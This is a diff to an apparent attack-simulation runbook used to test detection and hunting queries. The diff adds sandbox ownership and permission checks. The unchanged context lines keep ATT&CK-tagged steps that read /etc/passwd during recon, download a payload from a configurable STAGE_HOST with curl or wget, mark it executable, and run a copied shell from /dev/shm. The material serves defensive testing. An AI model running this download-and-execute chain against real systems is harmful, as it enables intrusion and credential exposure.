@@ -46,6 +46,7 @@ against a live tenant.
 
 ```bash
 L=/tmp/cortexsim-mp-037
+rm -rf "$L" && mkdir -m 700 "$L" || { echo "sandbox $L could not be created fresh: something else is at that path" >&2; exit 1; }
 mkdir -p "$L/stage"
 RECON='id; whoami; uname -a; hostname; cat /etc/passwd; ps -ef; ip addr'
 : > "$L/recon.out"
@@ -65,6 +66,7 @@ wc -l "$L/recon.out"
 
 ```bash
 L=/tmp/cortexsim-mp-037
+[ "$(stat -c %F:%u:%a "$L" 2>/dev/null)" = "directory:$(id -u):700" ] || { echo "sandbox $L is missing or not ours: step-01 did not complete" >&2; exit 1; }
 mkdir -p "$L/stage"
 curl -fsSL -m 5 -o /tmp/cortexsim-mp-037/stage/.x "http://${STAGE_HOST:-127.0.0.1}/x" || wget -q -T 5 -t 1 -O /tmp/cortexsim-mp-037/stage/.x "http://${STAGE_HOST:-127.0.0.1}/x" || : > /tmp/cortexsim-mp-037/stage/.x
 ls -la "$L/stage/.x"
@@ -79,6 +81,8 @@ ls -la "$L/stage/.x"
 `id: step-03` · identity `www-data` · [`T1222.002`](https://attack.mitre.org/techniques/T1222/002/) · platforms `linux` · descends from `step-02` via `process_lineage`
 
 ```bash
+L=/tmp/cortexsim-mp-037
+[ "$(stat -c %F:%u:%a "$L" 2>/dev/null)" = "directory:$(id -u):700" ] || { echo "sandbox $L is missing or not ours: step-01 did not complete" >&2; exit 1; }
 chmod +x /tmp/cortexsim-mp-037/stage/.x
 ls -l /tmp/cortexsim-mp-037/stage/.x
 ```
@@ -92,7 +96,7 @@ ls -l /tmp/cortexsim-mp-037/stage/.x
 `id: step-04` · identity `www-data` · [`T1620`](https://attack.mitre.org/techniques/T1620/) · platforms `linux` · descends from `step-03` via `process_lineage`
 
 ```bash
-mkdir -p /dev/shm/cortexsim-mp-037
+rm -rf /dev/shm/cortexsim-mp-037 && mkdir -m 700 /dev/shm/cortexsim-mp-037 || { echo "sandbox /dev/shm/cortexsim-mp-037 could not be created fresh: something else is at that path" >&2; exit 1; }
 cp "$(command -v dash || command -v sh)" /dev/shm/cortexsim-mp-037/x
 chmod 700 /dev/shm/cortexsim-mp-037/x
 /dev/shm/cortexsim-mp-037/x -c 'echo "cortexsim mp-037 stub pid $$"'
@@ -108,6 +112,8 @@ python3 -c 'import os; b=open("/dev/shm/cortexsim-mp-037/x","rb").read(); fd=os.
 `id: step-05` · identity `www-data` · [`T1105`](https://attack.mitre.org/techniques/T1105/) · platforms `linux` · descends from `step-01` via `process_lineage`
 
 ```bash
+L=/tmp/cortexsim-mp-037
+[ "$(stat -c %F:%u:%a "$L" 2>/dev/null)" = "directory:$(id -u):700" ] || { echo "sandbox $L is missing or not ours: step-01 did not complete" >&2; exit 1; }
 cd /tmp/cortexsim-mp-037/stage
 if [ "${STAGE_HOST:-127.0.0.1}" = 127.0.0.1 ]; then echo "STAGE_HOST unset: running the loopback form, which the hunting query excludes from its download signal" >&2; fi
 curl -fsS -m 5 --remote-name "http://${STAGE_HOST:-127.0.0.1}/x2" || :
@@ -165,6 +171,8 @@ python3 -m scripts.eal_simulator.cli run /tmp/mp-037-php2shell-inbound.yml --liv
 
 ```bash
 L=/tmp/cortexsim-mp-037
+[ "$(stat -c %F:%u:%a "$L" 2>/dev/null)" = "directory:$(id -u):700" ] || { echo "sandbox $L is missing or not ours: step-01 did not complete" >&2; exit 1; }
+S=/dev/shm/cortexsim-mp-037; [ "$(stat -c %F:%u:%a "$S" 2>/dev/null)" = "directory:$(id -u):700" ] || { echo "sandbox $S is missing or not ours: step-04 did not complete" >&2; exit 1; }
 ls -la "$L/stage" /dev/shm/cortexsim-mp-037
 find "$L" /dev/shm/cortexsim-mp-037 -type f -newer "$L/recon.out" > "$L/verify.txt"
 wc -l "$L/verify.txt"
